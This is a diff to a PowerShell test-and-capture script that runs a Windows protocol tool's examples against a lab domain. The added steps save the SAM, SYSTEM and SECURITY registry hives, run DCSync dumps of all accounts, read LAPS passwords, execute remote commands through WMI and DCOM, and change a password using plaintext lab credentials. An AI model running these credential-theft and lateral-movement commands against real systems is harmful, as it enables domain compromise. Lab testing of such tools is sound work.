@@ -157,21 +157,67 @@ Run-Example machine-role     $target
 Run-Example rpc-dclocator    $target "lab.local"
 
 # ═══════════════════════════════════════════════════════════════════════════
-# GROUP 10: DCOM / WMI (Windows-target-only for full response decode)
+# GROUP 10: Registry write ops (winreg MS-RRP)
+# ═══════════════════════════════════════════════════════════════════════════
+Run-Example rpc-regadd       $target "SOFTWARE\DnpTest" "TestVal" "sz" "hello"
+Run-Example rpc-regquery     $target "SOFTWARE\DnpTest" "TestVal"
+Run-Example rpc-regdel       $target "SOFTWARE\DnpTest" "TestVal"
+Run-Example rpc-regdel       $target "SOFTWARE\DnpTest"
+# Registry save (the secretsdump hive-grab mechanism)
+Run-Example rpc-regsave      $target "SAM" "C:\Windows\Temp\dnp-sam.hiv"
+Run-Example rpc-regsave      $target "SYSTEM" "C:\Windows\Temp\dnp-system.hiv"
+Run-Example rpc-regsave      $target "SECURITY" "C:\Windows\Temp\dnp-security.hiv"
+
+# ═══════════════════════════════════════════════════════════════════════════
+# GROUP 11: DCOM / WMI (Windows-target-only for full response decode)
 # ═══════════════════════════════════════════════════════════════════════════
 Run-Example dcom-ping        $dc
 Run-Example wmiquery         $target "SELECT Caption FROM Win32_OperatingSystem"
+Run-Example wmiexec          $target "whoami"
+Run-Example dcomexec         $target "whoami"
 
 # ═══════════════════════════════════════════════════════════════════════════
-# GROUP 11: Windows-only protocols (Task Scheduler, etc.)
+# GROUP 12: Windows-only protocols (Task Scheduler, Event Log, TS)
 # ═══════════════════════════════════════════════════════════════════════════
 Run-Example atexec              $target "whoami"
 Run-Example rpc-schtasks-list   $target
+Run-Example rpc-eventlog        $target "Security"
+Run-Example rpc-sessions-ts     $target
 
 # ═══════════════════════════════════════════════════════════════════════════
-# GROUP 12: smbexec (service-based exec, Windows-only)
+# GROUP 13: smbexec (service-based exec, Windows-only)
 # ═══════════════════════════════════════════════════════════════════════════
 Run-Example smbexec          $target "whoami"
+
+# ═══════════════════════════════════════════════════════════════════════════
+# GROUP 14: SAMR write ops (lab-only)
+# ═══════════════════════════════════════════════════════════════════════════
+Run-Example rpc-addcomputer  $target "DNPTEST01$"
+Run-Example rpc-changepw     $ldapTarget "TempLabPw!99"
+# Change the password back to the original
+Run-Example rpc-changepw     "lab.local/Administrator:TempLabPw!99@$dc" "LabAdmin!2026"
+
+# ═══════════════════════════════════════════════════════════════════════════
+# GROUP 15: SMB2 write ops (smbclient; lab-only)
+# ═══════════════════════════════════════════════════════════════════════════
+Run-Example smb2-mkdir       $target "NETLOGON" "dnp-test-dir"
+Run-Example smb2-put         $target "NETLOGON" "$repoDir\CLAUDE.md" "dnp-test-dir\test.txt"
+Run-Example smb2-ls          $target "NETLOGON" "dnp-test-dir"
+Run-Example smb2-rm          $target "NETLOGON" "dnp-test-dir\test.txt"
+Run-Example smb2-rmdir       $target "NETLOGON" "dnp-test-dir"
+
+# ═══════════════════════════════════════════════════════════════════════════
+# GROUP 16: DCSync / DRSUAPI (secretsdump remote — lab-only)
+# ═══════════════════════════════════════════════════════════════════════════
+Run-Example dcsync           $target "Administrator" "LAB"
+Run-Example dcsync-all       $target "LAB"
+
+# ═══════════════════════════════════════════════════════════════════════════
+# GROUP 17: LDAP query + write ops
+# ═══════════════════════════════════════════════════════════════════════════
+Run-Example ldap-query       $ldapTarget "(objectClass=domainDNS)" "objectSid,ms-DS-MachineAccountQuota"
+Run-Example get-laps         $ldapTarget
+Run-Example find-delegation  $ldapTarget
 
 # ── Stop capture & convert ───────────────────────────────────────────────
 Write-Host "[*] Stopping capture..."
